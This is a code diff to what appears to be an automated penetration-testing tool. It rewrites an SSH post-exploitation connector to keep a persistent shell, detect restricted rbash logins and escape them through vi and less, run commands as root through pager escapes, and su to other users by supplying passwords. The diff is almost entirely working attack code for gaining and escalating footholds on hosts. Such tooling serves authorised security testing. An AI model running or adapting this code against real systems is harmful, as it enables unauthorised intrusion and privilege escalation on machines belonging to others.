@@ -26,6 +26,7 @@ failing the run. In dry-run everything is modelled against the lab.
 from __future__ import annotations
 
 import re
+import time
 from dataclasses import dataclass, field
 from typing import Callable, Dict, List, Optional, Protocol, Tuple
 
@@ -192,13 +193,21 @@ def exploit_host(host: str, port: int, creds: List[Tuple[str, str]],
         whoami = sh.run("id")
         if audit:
             audit(user, "id")
-        restricted = "restricted" in sh.run("echo $0 2>&1").lower()
+        restricted = getattr(sh, "restricted", None)
+        escaped = getattr(sh, "escaped", None)
+        if restricted is None:                       # simulated shell
+            restricted = "rbash" in (sh.run("echo $0") or "").lower()
+            escaped = restricted                     # sim models a clean escape
+        note = ""
+        if restricted:
+            note = (" (restricted shell escaped)" if escaped
+                    else " (RESTRICTED shell — breakout failed)")
         out.append(Finding(
             "access", f"{host}:{port} [{user}]",
-            f"[HIGH] SSH foothold as {user}@{host}"
-            + (" (restricted shell escaped)" if restricted else ""),
+            f"[HIGH] SSH foothold as {user}@{host}" + note,
             {"service": "ssh", "host": host, "port": port, "user": user,
-             "severity": "high", "restricted_shell": restricted,
+             "severity": "high", "restricted_shell": bool(restricted),
+             "shell_escaped": bool(escaped),
              "evidence": [whoami.strip()[:200]], "validated": True},
             parent_target=host))
 
@@ -268,83 +277,187 @@ def run_foothold(findings: List[Finding],
 # --- real connector (paramiko) ---------------------------------------------
 
 class _ParamikoShell:
-    """A real SSH shell. Commands run through `bash -c` so a restricted login
-    shell (rbash) can't block them; interactive vectors use a PTY channel."""
+    """A real SSH shell over one persistent PTY.
+
+    Everything runs on a single interactive channel so state persists — crucially
+    the `su` user-switch, whose elevated shell must carry into the privesc that
+    follows. Commands complete on a sentinel echo rather than a fixed sleep, and
+    `su`/pager steps wait for the actual prompt (`Password:`, the pager) instead
+    of guessing with timers — the fragile part of interactive post-exploitation.
+    On first use it detects a restricted shell (rbash) and escapes to a plain
+    bash with a full PATH, so later commands aren't blocked."""
 
     def __init__(self, client, user: str, timeout: float):
         self._c = client
         self.user = user
         self._timeout = timeout
+        self._chan = None
+        self._seq = 0
+        self.restricted = False
+        self.escaped = False
 
+    # -- low-level channel helpers -----------------------------------------
+    def _drain(self) -> str:
+        ch = self._chan
+        buf = ""
+        time.sleep(0.1)
+        while ch is not None and ch.recv_ready():
+            try:
+                buf += ch.recv(65535).decode("utf-8", "replace")
+            except Exception:
+                break
+        return buf
+
+    def _read_until(self, needle: str, timeout: float) -> str:
+        ch = self._chan
+        buf = ""
+        deadline = time.time() + timeout
+        while time.time() < deadline:
+            if ch.recv_ready():
+                try:
+                    buf += ch.recv(65535).decode("utf-8", "replace")
+                except Exception:
+                    break
+                if needle in buf:
+                    break
+            else:
+                time.sleep(0.05)
+        return buf
+
+    def _still_restricted(self, ch) -> bool:
+        """True while the shell refuses an absolute-path command — the tell-tale
+        of rbash, which blocks command names containing '/'. A trailing sentinel
+        echo (an unrestricted builtin) always runs, so we read past the command
+        echo to the real result instead of stopping at the typed line."""
+        self._seq += 1
+        tag = "HAN_FREE_%d" % self._seq
+        done = "HAN_DONE_%d" % self._seq
+        ch.send("/bin/echo " + tag + " ; echo " + done + "\n")
+        out = self._read_until(done, min(self._timeout, 5))
+        low = out.lower()
+        if "restricted" in low or "not found" in low:
+            return True
+        # a free shell prints the tag on its own output line in ADDITION to the
+        # PTY's echo of the typed command (>=2); rbash only echoes the command
+        return out.count(tag) < 2
+
+    def _escape_restricted(self, ch) -> bool:
+        """Break out of rbash through an interactive program it still permits.
+        rbash forbids `exec`, PATH edits and '/'-qualified command names, so
+        `exec bash` cannot work — but an editor or pager can spawn an
+        unrestricted shell. Returns True once an absolute-path command runs."""
+        # 1) vi/vim: ':set shell=/bin/bash' then ':shell' spawns a plain bash
+        for editor in ("vi", "vim"):
+            ch.send(editor + "\n")
+            time.sleep(0.8)
+            self._drain()
+            ch.send("\x1b:set shell=/bin/bash\r")
+            time.sleep(0.3)
+            ch.send("\x1b:shell\r")
+            time.sleep(0.8)
+            self._drain()
+            if not self._still_restricted(ch):
+                return True
+            # not freed — leave the editor cleanly before the next attempt
+            ch.send("\x1b:q!\r")
+            time.sleep(0.3)
+            self._drain()
+        # 2) less: '!' runs a shell from inside the pager
+        ch.send("less /etc/profile\n")
+        time.sleep(0.8)
+        self._drain()
+        ch.send("!/bin/bash\r")
+        time.sleep(0.6)
+        self._drain()
+        if not self._still_restricted(ch):
+            return True
+        ch.send("q\n")                      # leave the pager if it didn't work
+        time.sleep(0.2)
+        self._drain()
+        return False
+
+    def _pty(self):
+        if self._chan is None:
+            ch = self._c.invoke_shell(width=220, height=50)
+            ch.settimeout(self._timeout)
+            self._chan = ch
+            time.sleep(0.8)
+            banner = self._drain()
+            # detect a restricted shell before escaping it
+            ch.send('echo "shell=$0 $SHELL"\n')
+            probe = self._read_until("shell=", min(self._timeout, 6))
+            self.restricted = "rbash" in (banner + probe).lower()
+            self.escaped = not self.restricted
+            # free a restricted login shell so later commands (sudo -l, su, the
+            # privesc vector) aren't blocked. Confirm with an absolute-path probe
+            # rather than trusting a single escape trick.
+            if self.restricted:
+                self.escaped = self._escape_restricted(ch)
+            # restore a full PATH: harmless on an already-free shell, and needed
+            # after a vi/less breakout drops into a bare bash
+            ch.send("export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:"
+                    "/usr/bin:/sbin:/bin 2>/dev/null\n")
+            time.sleep(0.2)
+            self._drain()
+        return self._chan
+
+    def _clean(self, buf: str, marker: str) -> str:
+        return "\n".join(l for l in buf.splitlines() if marker not in l)
+
+    # -- Shell protocol -----------------------------------------------------
     def run(self, cmd: str) -> str:
-        import shlex
-        wrapped = "bash -c " + shlex.quote(cmd)
+        """Run a command on the persistent shell; returns its output. Completion
+        is detected by a unique sentinel echo, not a timer."""
         try:
-            _in, _out, _err = self._c.exec_command(wrapped, timeout=self._timeout)
-            return (_out.read().decode("utf-8", "replace")
-                    + _err.read().decode("utf-8", "replace"))
+            ch = self._pty()
+            self._seq += 1
+            marker = "__HAN_%d__" % self._seq
+            ch.send(cmd + " ; echo " + marker + "\n")
+            buf = self._read_until(marker, self._timeout)
+            return self._clean(buf, marker)
         except Exception as e:                       # pragma: no cover
             return f"[ssh-error] {e}"
 
     def run_pager(self, launch: str, escape: str) -> str:
-        """Launch a pager-style command and escape to `escape` (e.g. !id)."""
+        """Open a pager-style command and escape to `escape` (e.g. !id). Reads
+        until the escaped command's output (uid=) appears, then quits the pager."""
         try:
-            chan = self._c.invoke_shell()
-            chan.settimeout(self._timeout)
-            import time
-            time.sleep(0.5)
-            chan.send(launch + "\n")
-            time.sleep(1.0)
-            chan.send(escape + "\n")
-            time.sleep(1.0)
-            chan.send("q\n")
-            time.sleep(0.5)
-            buf = b""
-            while chan.recv_ready():
-                buf += chan.recv(65535)
-            chan.close()
-            return buf.decode("utf-8", "replace")
+            ch = self._pty()
+            ch.send(launch + "\n")
+            time.sleep(0.8)
+            self._drain()                       # let the pager paint
+            ch.send(escape + "\n")              # !id -> runs id as root
+            out = self._read_until("uid=", min(self._timeout, 8))
+            ch.send("q\n")                      # leave the pager
+            time.sleep(0.2)
+            self._drain()
+            return out
         except Exception as e:                       # pragma: no cover
             return f"[ssh-error] {e}"
 
     def su(self, user: str, password: str) -> bool:
-        """`su` to another user over a PTY, feeding the password. On success the
-        shell stays as that user for subsequent commands."""
+        """`su` to another user, waiting for the password prompt before sending
+        the password. On success the shell stays as that user."""
         try:
-            chan = getattr(self, "_pty", None)
-            if chan is None:
-                chan = self._c.invoke_shell()
-                chan.settimeout(self._timeout)
-                self._pty = chan
-            import time
-            time.sleep(0.3)
-            chan.send(f"su {user}\n")
-            time.sleep(0.8)
-            chan.send(password + "\n")
-            time.sleep(1.0)
-            out = b""
-            while chan.recv_ready():
-                out += chan.recv(65535)
-            whoami = self._pty_run(f"id")
-            if f"({user})" in whoami or f"uid=" in whoami and user in whoami:
+            ch = self._pty()
+            ch.send("su " + user + "\n")
+            # wait for 'Password:' / 'password:' rather than a fixed sleep
+            self._read_until("assword", min(self._timeout, 8))
+            ch.send(password + "\n")
+            time.sleep(0.5)
+            self._drain()
+            who = self.run("id")
+            if ("(" + user + ")") in who or (user in who and "uid=" in who):
                 self.user = user
                 return True
             return False
         except Exception:                            # pragma: no cover
             return False
 
-    def _pty_run(self, cmd: str) -> str:
-        import time
-        chan = self._pty
-        chan.send(cmd + "\n")
-        time.sleep(0.6)
-        out = b""
-        while chan.recv_ready():
-            out += chan.recv(65535)
-        return out.decode("utf-8", "replace")
-
     def close(self) -> None:
         try:
+            if self._chan is not None:
+                self._chan.close()
             self._c.close()
         except Exception:                            # pragma: no cover
             pass
